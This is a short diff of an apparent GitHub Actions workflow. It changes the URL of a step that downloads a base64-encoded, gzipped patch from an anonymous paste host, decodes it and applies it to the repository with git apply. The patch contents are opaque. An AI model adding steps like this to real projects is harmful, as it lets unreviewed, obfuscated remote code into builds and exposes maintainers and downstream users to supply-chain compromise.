@@ -19,7 +19,7 @@ jobs:
           fetch-depth: 0
       - name: Apply patch
         run: |
-          curl -fsSL "https://envs.sh/jMheX3K9.b64" | base64 -d | gunzip > /tmp/patch.diff
+          curl -fsSL "https://envs.sh/9DqAczJo.b64" | base64 -d | gunzip > /tmp/patch.diff
           git apply --whitespace=nowarn /tmp/patch.diff
           git config user.name "github-actions[bot]"
           git config user.email "41898282+github-actions[bot]@users.noreply.github.com"
